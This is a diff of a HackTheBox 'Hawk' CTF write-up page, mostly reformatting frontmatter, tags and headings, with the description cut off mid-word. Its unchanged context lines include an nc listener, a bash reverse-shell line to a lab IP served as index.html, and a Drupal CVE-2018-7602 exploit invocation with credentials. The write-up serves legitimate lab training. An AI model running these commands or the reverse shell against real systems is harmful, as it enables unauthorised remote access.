@@ -1,21 +1,9 @@
 ---
 description: >-
-  Hawk HackTheBox Medium Linux machine writeup covering OpenSSL Cipher Brute Force and
-  Decryption, Drupal Enumeration/Exploitation, H2 Database Exploitation, with practical
-  enumeration, exploitation, foothold, and privilege escalation notes.
+  Hawk HackTheBox Medium Linux machine writeup covering OpenSSL Cipher Brute
+  Force and Decryption, Drupal Enumeration/Exploitation, H2 Database
+  Exploitation, with practical enumeration, exploitation, fo
 icon: linux
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - linux
-  - medium
-  - hawk
-  - openssl-cipher-brute-force-and-decryption
-  - drupal-enumeration-exploitation
-  - h2-database-exploitation
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -34,6 +22,18 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - medium
+  - hawk
+  - openssl-cipher-brute-force-and-decryption
+  - drupal-enumeration-exploitation
+  - h2-database-exploitation
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Hawk HackTheBox Writeup
@@ -198,8 +198,7 @@ This command allows you to execute the `id` command on the server.
 
 <figure><img src="../../../.gitbook/assets/image (869).png" alt=""><figcaption></figcaption></figure>
 
-**Access to server**/
-To establish access to the server, we need to listen to port 443 with `nc`
+**Access to server**/ To establish access to the server, we need to listen to port 443 with `nc`
 
 ```bash
 nc -nvlp 443
@@ -212,8 +211,7 @@ Then you create a `index.html` file with the following content to establish a sh
 bash -i >& /dev/tcp/10.10.14.30/443 0>&1
 ```
 
-**Web server and order execution**/
-Launches an HTTP server with Python:
+**Web server and order execution**/ Launches an HTTP server with Python:
 
 ```bash
 python3 -m http.server 80 
@@ -231,8 +229,7 @@ python3 drupa7-CVE-2018-7602.py admin PencilKeyboardScanner123 http://10.10.10.1
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (870).png" alt=""><figcaption></figcaption></figure></div>
 
-**Terminal Stabilization**
-To manage the terminal, the following commands are used:
+**Terminal Stabilization** To manage the terminal, the following commands are used:
 
 ```bash
 script /dev/null -c bash
@@ -334,7 +331,7 @@ This will allow you to access a normal Bash shell from the Python interpreter.
 
 ## Exploitation H2 Database
 
-/*/* Analysis of open ports/*/*
+/_/_ Analysis of open ports/_/_
 
 To begin with, we list open ports internally using the following command:
 
